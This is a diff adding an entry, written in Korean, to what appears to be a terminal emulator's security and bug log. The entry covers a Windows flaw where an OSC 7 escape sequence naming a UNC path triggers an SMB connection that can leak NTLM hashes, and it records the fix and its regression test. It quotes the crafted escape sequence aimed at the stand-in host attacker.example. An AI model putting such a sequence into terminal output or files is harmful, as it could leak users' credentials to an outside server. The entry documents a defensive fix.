@@ -2408,3 +2408,10 @@
 - 까닭: 셸 통합 스크립트·테마·글꼴은 이미 실행 파일에 `include_str!`·`include_bytes!`와 build.rs로 묶여 있다(셸 통합은 시작할 때 사용자 전용 0700 폴더에 풀린다). 찾는 길을 더하면 현재 작업 폴더나 환경 변수가 가리키는 폴더의 파일이 셸에 실려 실행된다
 - 고침: 길을 더하지 않았다(ADR-123). 묶음 시험은 환경을 비운 빈 작업 폴더에서 풀린 실행 파일만으로 `+list-themes`가 넣어 둔 테마를 내는지 본다
 
+## 174. 윈도우에서 화면에 찍힌 OSC 7이 UNC 경로를 작업 폴더로 알리면 그 서버에 SMB로 붙는다
+
+- 언제: 2026-12-10, #1151 PR 보안 검토(코드 읽기, 윈도우에서 재지 않음)
+- 증상: 화면에 찍힌 글이 `ESC ] 7 ; kitty-shell-cwd://localhost//attacker.example/share BEL`(또는 `file://localhost/%2F%2Fattacker.example/share`)을 담으면, 윈도우에서 앱이 `//attacker.example/share`를 UNC 경로로 읽고 폴더인지 본다(`osc7_is_local`의 `is_dir`). 그때 그 서버에 SMB로 붙어 사용자의 NTLM 해시가 나갈 수 있다
+- 까닭: OSC 7은 셸이 아닌 아무 프로그램(`cat`한 파일, ssh 너머 서버)도 보낼 수 있다. UNC를 거르는 일은 PowerShell 셸 통합 스크립트에만 있었고, 앱의 `drive_path`는 `/C:/x`만 바꾸고 나머지는 그대로 넘겼다. 윈도우 빌드가 생긴 때(#1148)부터 있던 길이다
+- 고침: 윈도우에서는 드라이브 글자로 시작하는 경로(`/C:`, `/C:/…`)만 받고 나머지(UNC, `/\서버\공유`, `//?/…`, `//./…`, `/Users/…`)는 신호를 버린다(`notify.rs`의 `drive_path`가 `Option`을 돌려줌, 시험 `osc7_windows_paths_must_start_with_a_drive`). 고친 부분만 되돌리면 시험이 `left: Some("/Users/me"), right: None`으로 실패한다
+- 배운 것: 믿을 수 없는 입력의 경계는 보내는 쪽(셸 스크립트)이 아니라 받는 쪽(앱)에 둔다. 경로를 "보기만" 하는 호출(`is_dir`, `canonicalize`)도 윈도우에서는 네트워크 접속이 된다(ADR-119의 `file://` 경계와 같은 일)
